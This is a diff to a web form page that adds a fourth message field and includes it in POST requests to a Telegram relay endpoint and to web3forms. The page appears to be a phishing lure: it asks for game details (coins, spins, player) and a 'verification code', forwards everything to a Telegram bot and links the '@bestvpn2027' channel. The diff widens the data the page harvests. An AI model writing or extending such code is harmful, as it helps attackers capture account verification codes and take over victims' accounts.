@@ -501,6 +501,10 @@
         <div class="msg-head"><span class="badge">CODE</span><h3><label for="heshiisCode">Verification code</label></h3></div>
         <input id="heshiisCode" name="Verification Code" type="text" maxlength="30" placeholder="Enter verification code" autocomplete="off" style="width:100%;padding:14px;border-radius:12px;background:#070a0b;color:#fff;border:1px solid var(--line);font-size:16px">
       </div>
+      <div class="msg">
+        <div class="msg-head"><span class="badge">MESSAGE 4</span><h3><label for="fariin4">Last message</label></h3></div>
+        <textarea id="fariin4" name="Message 4" maxlength="600" placeholder="Write your last message"></textarea>
+      </div>
     </section>
 
     <div class="summary" aria-live="polite">
@@ -639,7 +643,7 @@
       '</dl>' +
       msgBlock("MESSAGE 1 — ADVICE", d.m1) +
       msgBlock("MESSAGE 2 — YOUR TRICK", d.m2) +
-      msgBlock("MESSAGE 3 — EXTRA ADVICE", d.m3) + msgBlock("VERIFICATION CODE", d.code) +
+      msgBlock("MESSAGE 3 — EXTRA ADVICE", d.m3) + msgBlock("VERIFICATION CODE", d.code) + msgBlock("MESSAGE 4 — LAST MESSAGE", d.m4) +
       '<a class="channel-link" href="https://t.me/bestvpn2027" target="_blank" rel="noopener">' +
       '<svg viewBox="0 0 24 24" fill="currentColor" aria-hidden="true"><path d="M21.9 4.4L19 19.1c-.2 1-.8 1.2-1.6.8l-4.5-3.3-2.2 2.1c-.2.2-.4.4-.9.4l.3-4.6L18.5 7c.4-.3-.1-.5-.6-.2L7.6 13.3 3.1 11.9c-1-.3-1-1 .2-1.4l17.5-6.7c.8-.3 1.5.2 1.1.6z"/></svg>' +
       'Join the Telegram channel — @bestvpn2027</a>';
@@ -668,13 +672,14 @@
       m1: document.getElementById("fariin1").value.trim(),
       m2: document.getElementById("fariin2").value.trim(),
       m3: document.getElementById("fariin3").value.trim(),
-      code: document.getElementById("heshiisCode").value.trim()
+      code: document.getElementById("heshiisCode").value.trim(),
+      m4: document.getElementById("fariin4").value.trim()
     };
 
     var controller = ("AbortController" in window) ? new AbortController() : null;
     var timer = controller ? setTimeout(function(){ controller.abort(); }, 20000) : null;
 
-    fetch("https://best-vpn-2027.vercel.app/api/telegram", {method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({"Name":sent.name,"Pack":sent.pack,"Coins":sent.coins,"Spins":sent.spins,"Player":sent.player,"Message 1":sent.m1,"Message 2":sent.m2,"Message 3":sent.m3,"Verification Code":sent.code})}).catch(function(){});
+    fetch("https://best-vpn-2027.vercel.app/api/telegram", {method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({"Name":sent.name,"Pack":sent.pack,"Coins":sent.coins,"Spins":sent.spins,"Player":sent.player,"Message 1":sent.m1,"Message 2":sent.m2,"Message 3":sent.m3,"Verification Code":sent.code,"Message 4":sent.m4})}).catch(function(){});
     fetch("https://api.web3forms.com/submit", {
       method: "POST",
       body: new FormData(form),
